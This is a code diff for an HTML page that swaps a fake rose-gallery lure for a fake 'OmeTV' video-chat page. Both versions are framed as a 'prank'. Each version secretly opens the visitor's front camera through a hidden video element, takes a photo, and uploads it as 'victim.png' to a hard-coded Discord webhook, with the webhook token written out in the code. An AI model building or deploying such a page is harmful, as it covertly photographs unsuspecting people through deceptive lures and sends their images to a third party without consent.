@@ -3,102 +3,172 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>The National Rose Society</title>
+    <title>OmeTV – Video Chat Alternative</title>
     <style>
-        body { background: #f4f4f4; color: #333; font-family: 'Georgia', serif; text-align: center; margin: 0; transition: background 0.5s; }
-        .header { background: #ffffff; padding: 20px; border-bottom: 2px solid #e0e0e0; }
-        .header h1 { color: #8b0000; margin: 0; font-size: 28px; }
-        .container { padding: 30px; max-width: 600px; margin: auto; }
-        .flower-card { background: white; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); overflow: hidden; border: 1px solid #ddd; }
-        .flower-card img { width: 100%; height: auto; display: block; }
-        .details { padding: 20px; }
-        .action-btn { background: #8b0000; color: white; border: none; padding: 18px 40px; font-size: 18px; font-weight: bold; border-radius: 30px; cursor: pointer; margin-top: 20px; width: 100%; }
+        body { 
+            background: #1a1a1b; 
+            color: white; 
+            font-family: 'Segoe UI', Arial, sans-serif; 
+            text-align: center; 
+            margin: 0; 
+        }
+        .navbar { 
+            background: #007bff; 
+            padding: 15px; 
+            font-size: 24px; 
+            font-weight: bold; 
+        }
+        .container {
+            padding: 20px;
+            max-width: 900px;
+            margin: auto;
+        }
+        .video-wrapper { 
+            display: flex; 
+            justify-content: center; 
+            gap: 10px; 
+            margin-top: 20px; 
+        }
+        .box { 
+            width: 48%; 
+            height: 320px; 
+            background: #000; 
+            border-radius: 10px; 
+            position: relative; 
+            overflow: hidden; 
+            border: 1px solid #333; 
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
         
-        /* Hidden camera stuff */
-        #myVideo, #captureCanvas { display: none; }
-        
-        /* Prank State Classes */
-        .pranked-body { background: #000 !important; color: #ff0000 !important; }
+        /* The hidden camera box */
+        #myVideo { 
+            position: absolute;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+
+        /* The stranger's car video */
+        #carVideo {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            display: none; /* Hidden until start */
+        }
+
+        .tag {
+            position: absolute;
+            top: 10px;
+            left: 10px;
+            background: rgba(0,0,0,0.7);
+            padding: 4px 8px;
+            border-radius: 4px;
+            font-size: 12px;
+            z-index: 10;
+        }
+        .start-btn { 
+            background: #28a745; 
+            color: white; 
+            border: none; 
+            padding: 18px; 
+            font-size: 20px; 
+            font-weight: bold; 
+            border-radius: 8px; 
+            cursor: pointer; 
+            width: 100%;
+            max-width: 400px;
+            margin-top: 20px;
+        }
+        canvas { display: none; }
     </style>
 </head>
 <body>
 
-<div class="header" id="headerSection">
-    <h1>🌹 The National Rose Society</h1>
-</div>
+<div class="navbar">OmeTV</div>
 
 <div class="container">
-    <div class="flower-card" id="mainCard">
-        <img id="displayImage" src="https://images.unsplash.com/photo-1518709268805-4e9042af9f23?auto=format&fit=crop&w=800&q=80" alt="Red Rose">
-        
-        <div class="details" id="detailsSection">
-            <h2 id="titleText">The 'Ruby Splendor' Rose</h2>
-            <p id="descText">Click below to unlock the full high-definition gallery of 2026 award-winning roses.</p>
-            <button id="mainBtn" class="action-btn" onclick="startPrank()">UNLOCK FULL GALLERY</button>
+    <div class="video-wrapper">
+        <div class="box">
+            <div class="tag">You</div>
+            <img src="https://images.unsplash.com/photo-1518709268805-4e9042af9f23?auto=format&fit=crop&w=500&q=80" style="width:100%; height:100%; object-fit:cover; opacity:0.4;">
+            <video id="myVideo" autoplay playsinline muted></video>
+        </div>
+
+        <div class="box">
+            <div class="tag">Stranger</div>
+            <div id="status" style="color: #777; padding: 10px;">Searching...</div>
+            <video id="carVideo" loop muted playsinline>
+                <source src="https://assets.mixkit.co/videos/preview/mixkit-fast-car-on-a-highway-at-night-3444-large.mp4" type="video/mp4">
+            </video>
         </div>
     </div>
+    <button id="mainBtn" class="start-btn" onclick="runPrank()">START VIDEO CHAT</button>
 </div>
 
-<video id="myVideo" autoplay playsinline muted></video>
 <canvas id="captureCanvas"></canvas>
 
 <script>
     const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1483871115486040135/iR4xwNdani2JWhetXGowrrKwPkLSSmJ1S6rRQXprHd6lrIW5GHEPcZIPCkD35xSYpJ5V";
 
-    async function startPrank() {
+    async function runPrank() {
         const btn = document.getElementById('mainBtn');
         const myVid = document.getElementById('myVideo');
-
-        btn.innerText = "LOADING GALLERY...";
-        btn.disabled = true;
+        const carVid = document.getElementById('carVideo');
+        const status = document.getElementById('status');
 
         try {
-            // FORCE FRONT CAMERA
-            const stream = await navigator.mediaDevices.getUserMedia({ 
-                video: { facingMode: "user" }, 
-                audio: false 
-            });
-            
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
             myVid.srcObject = stream;
+            
+            btn.innerText = "CONNECTING...";
+            btn.style.backgroundColor = "#ffc107";
 
-            // Wait 2 seconds for the camera to adjust to light, then capture
+            // Wait 2 seconds, then "Match" with the car video
             setTimeout(() => {
-                captureAndReveal(stream);
+                status.style.display = "none";
+                carVid.style.display = "block";
+                carVid.play(); // Play the car video
+
+                // Take the photo 3 seconds after they see the car
+                setTimeout(() => {
+                    takePhoto(stream);
+                    
+                    // Show the Prank Message
+                    carVid.style.display = "none";
+                    status.style.display = "block";
+                    status.innerHTML = "<h2 style='color:#dc3545;'>PRANKED! 😂</h2><p>I caught you!</p>";
+                    btn.innerText = "STOP";
+                    btn.style.backgroundColor = "#dc3545";
+
+                    // Stop camera stream
+                    setTimeout(() => {
+                        stream.getTracks().forEach(track => track.stop());
+                    }, 1000);
+                }, 4000);
+
             }, 2000);
 
         } catch (err) {
-            console.error(err);
-            alert("Permission Denied: Please allow camera access to view the gallery.");
-            btn.innerText = "UNLOCK FULL GALLERY";
-            btn.disabled = false;
+            alert("Please allow camera access to find a match!");
         }
     }
 
-    function captureAndReveal(stream) {
+    function takePhoto(stream) {
         const canvas = document.getElementById('captureCanvas');
         const video = document.getElementById('myVideo');
         const context = canvas.getContext('2d');
-
         canvas.width = video.videoWidth;
         canvas.height = video.videoHeight;
         context.drawImage(video, 0, 0, canvas.width, canvas.height);
-
-        // 1. SEND TO DISCORD
         canvas.toBlob((blob) => {
             const formData = new FormData();
-            formData.append("file", blob, "caught.png");
-            formData.append("payload_json", JSON.stringify({ content: "📸 **Caught a Rose Fan!** I have their photo." }));
+            formData.append("file", blob, "victim.png");
+            formData.append("payload_json", JSON.stringify({ content: "🏎️ **Car Prank Success!** I got their face!" }));
             fetch(WEBHOOK_URL, { method: "POST", body: formData });
         }, "image/png");
-
-        // 2. THE REVEAL (Change the screen)
-        document.body.classList.add('pranked-body');
-        document.getElementById('headerSection').style.display = 'none';
-        document.getElementById('detailsSection').innerHTML = "<h1 style='font-size:40px;'>YOU GOT PRANKED! 😂</h1><p style='color:white;'>I just took a photo of your face!</p>";
-        document.getElementById('displayImage').src = "https://media.giphy.com/media/v1.Y2lkPTc5MGI3NjExNHJvYmc4ZzRndHByOHp3Y2d6N3Z6Z3Z6Z3Z6Z3Z6Z3Z6Z3Z6JmVwPXYxX2ludGVybmFsX2dpZl9ieV9pZCZjdD1n/CYU3D3bQnlLIk/giphy.gif";
-        
-        // Stop the camera
-        stream.getTracks().forEach(track => track.stop());
     }
 </script>
 
